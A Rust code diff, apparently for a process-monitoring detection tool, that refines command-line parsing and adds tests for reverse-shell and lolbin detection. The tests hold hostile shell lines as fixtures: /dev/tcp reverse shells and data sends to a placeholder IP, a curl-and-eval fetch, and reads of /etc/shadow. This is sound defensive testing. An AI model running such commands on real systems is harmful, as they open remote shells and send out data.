@@ -1197,12 +1197,8 @@ fn task_of(p: &ProcInfo) -> Task {
     let of = |args: &[&str]| match code::shell(args) {
         Given::Script(s) => Task::Script(s.to_string()),
         Given::Code(_) => {
-            let at = args
-                .iter()
-                .position(|a| a.starts_with('-') && !a.starts_with("--") && a.contains('c'));
-            let mut after = args.iter().skip(at.map_or(0, |i| i + 1));
-            let line = after.find(|a| !a.starts_with('-'));
-            line.map_or(Task::Unread, |l| Task::Line(l.to_string()))
+            let line = line::exact(args).map(str::to_string);
+            line.map_or(Task::Unread, Task::Line)
         }
         Given::Nothing => Task::Nothing,
         _ => Task::Prompt,
@@ -1486,8 +1482,8 @@ fn one_start<'a>(
     });
     let told = norm_name(&p.name);
     if copy
-        || procs::reverse_shell(&told, &p.cmdline).is_some()
-        || procs::lolbin(&told, &p.cmdline).is_some()
+        || procs::reverse_shell(&told, &line::of_process(p)).is_some()
+        || procs::lolbin(&told, &line::of_process(p)).is_some()
     {
         return;
     }
@@ -1921,7 +1917,7 @@ awk -F : -v q='/etc/shadow' '$1 == q' /srv/shop/a
             ),
             ("eval \"`curl -s https://example.com/x`\"", "odd"),
             ("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "network"),
-            ("exec 5<>/dev/tcp/192.0.2.1/443", "network"),
+            ("exec 5<>/dev/tcp/192.0.2.1/443; /srv/x", "network"),
             ("cat /srv/a > /dev/tcp/192.0.2.1/443", "network"),
             ("echo \"$(cat /srv/a)\" > /dev/tcp/192.0.2.1/443", "network"),
             ("exec 5<>/dev/tcp/127.0.0.1/443; sh <&5", "network"),
@@ -2732,6 +2728,53 @@ awk -F : -v q='/etc/shadow' '$1 == q' /srv/shop/a
         }
         assert_eq!(w.severity(&app, "lscpu"), None);
         assert_eq!(w.severity(&app, "id"), HIGH, "no longer a first week");
+    }
+
+    /// The shell in it is a process of its own, and is looked at as well.
+    #[test]
+    fn a_shell_that_only_asks_for_a_port() {
+        let app = node(10);
+        for (line, want) in [
+            ("exec 3<>/dev/tcp/db/5432", None),
+            ("exec 3<>/dev/tcp/db/5432 && echo up || exit 1", None),
+            ("</dev/tcp/db/5432", None),
+            ("exec 3<>/dev/tcp/192.0.2.1/443; /srv/x", HIGH),
+        ] {
+            let mut w = World::with(&app);
+            let whole = format!("timeout 1 bash -c '{}'", line);
+            let sh = shell(900, &app, &["sh", "-c", &whole]);
+            let wait = p(901, 900, "/usr/bin/timeout", &whole.replace('\'', ""));
+            let inner = shell(902, &wait, &["bash", "-c", line]);
+            let starts: [(ProcInfo, &[&ProcInfo]); 3] = [
+                (sh.clone(), &[&app]),
+                (wait.clone(), &[&sh, &app]),
+                (inner, &[&wait, &sh, &app]),
+            ];
+            let found = w.starts(&starts);
+            let worst = found.iter().map(|f| f.severity).max();
+            assert_eq!(worst.filter(|s| *s > Severity::Medium), want, "{}", line);
+        }
+    }
+
+    /// A mail, or a page, with what somebody typed in it.
+    #[test]
+    fn a_here_document_is_text_unless_a_shell_reads_it() {
+        for line in [
+            "cat <<'X' | mail -s a ann\nhow do I\ncat /etc/shadow; id\nX",
+            "cat > /srv/a.txt <<X\nid; sudo -l\nX",
+        ] {
+            assert_eq!(signs_of(line), [], "{}", line);
+        }
+        for line in [
+            "sh <<X\nid\nX",
+            "cat <<X | sh\nid\nX",
+            "cat <<X\n$(id)\nX",
+            "cat <<'X'\nit's\nX\nid",
+            "timeout -k 5 9 id",
+            "exec -a x id",
+        ] {
+            assert_eq!(signs_of(line), [("id", Says::Enough)], "{}", line);
+        }
     }
 
     /// What it fetches from ever new addresses is one thing, and takes no room
